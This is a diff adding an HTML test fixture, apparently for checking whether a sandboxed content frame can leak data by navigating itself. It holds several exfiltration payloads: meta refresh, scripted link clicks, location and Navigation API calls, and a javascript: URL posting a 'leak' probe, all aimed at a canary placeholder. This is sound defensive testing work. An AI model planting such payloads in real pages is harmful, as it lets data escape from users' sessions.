@@ -1,0 +1,11 @@
+<!-- t3-attack {"row": "Data leaves by a link, redirect, meta refresh", "type": "html", "scripts": true, "attack": "the content frame navigates itself"} -->
+<meta http-equiv="refresh" content="1;url=__CANARY__/meta-refresh-scripts-on">
+<a id="a" href="__CANARY__/link-self">x</a><a id="b" href="__CANARY__/link-target-self" target="_self">y</a>
+<script>
+document.getElementById("a").click();
+document.getElementById("b").click();
+setTimeout(() => { try { location.replace("__CANARY__/location-replace"); } catch (e) {} }, 100);
+setTimeout(() => { try { location.assign("__CANARY__/location-assign"); } catch (e) {} }, 200);
+setTimeout(() => { try { window.navigation && navigation.navigate("__CANARY__/navigation-api"); } catch (e) {} }, 300);
+setTimeout(() => { try { location.href = "javascript:top.postMessage({probe:'leak',what:'javascript: url'},'*')"; } catch (e) {} }, 400);
+</script>
